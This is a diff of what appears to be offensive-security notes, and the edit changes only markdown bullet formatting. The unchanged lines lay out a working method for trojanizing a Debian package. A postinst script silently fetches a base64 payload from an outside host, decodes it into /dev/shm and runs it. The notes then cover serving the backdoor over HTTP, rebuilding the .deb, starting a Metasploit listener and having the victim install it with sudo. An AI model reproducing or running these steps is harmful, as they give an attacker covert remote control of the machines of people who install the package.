@@ -24,21 +24,21 @@
 - `cd (.deb file)/`
 - `cd DEBIAN/`
 - `ls`
-**( IF THE .DEB FILE DOES NOT HAVE A postinst FILE, MAKE ONE: )**
+- **( IF THE .DEB FILE DOES NOT HAVE A postinst FILE, MAKE ONE: )**
 - `touch postinst`
 - `nano postinst`
   - `#!/bin/sh`
   - `curl --silent http://192.168.77.60/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 \&`
   - `exit 0`
 - `chmod 0755 postinst`
-**( GO BACK TO YOUR PARENT / Downloads DIRECTORY )**
+- **( GO BACK TO YOUR PARENT / Downloads DIRECTORY )**
 - `base64 backdoor > y.b`
 - `python3 -m http.server 4000`
 - `mv (.deb file.deb) (.deb file.deb.bk)`
 - `dpkg-deb -b (.deb file)`
-**( THEN START METASPLOIT LISTENER )** 
+- **( THEN START METASPLOIT LISTENER )** 
 
-**( ON LINUX )**
+- **( ON LINUX )**
 - `curl (.deb file.deb)`
 - sudo dpkg -i (.deb file.deb)
 
